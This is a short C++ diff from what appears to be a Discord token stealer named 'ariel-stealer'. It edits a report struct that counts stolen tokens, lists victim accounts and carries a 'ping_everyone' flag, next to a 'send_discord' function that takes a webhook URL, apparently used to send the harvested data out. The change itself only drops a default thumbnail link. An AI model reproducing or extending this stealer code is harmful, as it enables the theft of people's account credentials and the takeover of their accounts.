@@ -86,8 +86,7 @@ struct discord_report {
     std::size_t tokens = 0;
     bool ping_everyone = false;
     std::vector<discord_account> accounts;
-    std::string thumbnail_url =
-        "https://raw.githubusercontent.com/ihateapples/ariel-stealer/refs/heads/main/icon.png";
+    std::string thumbnail_url;
 };
 
 result send_discord(const std::string& webhook_url,
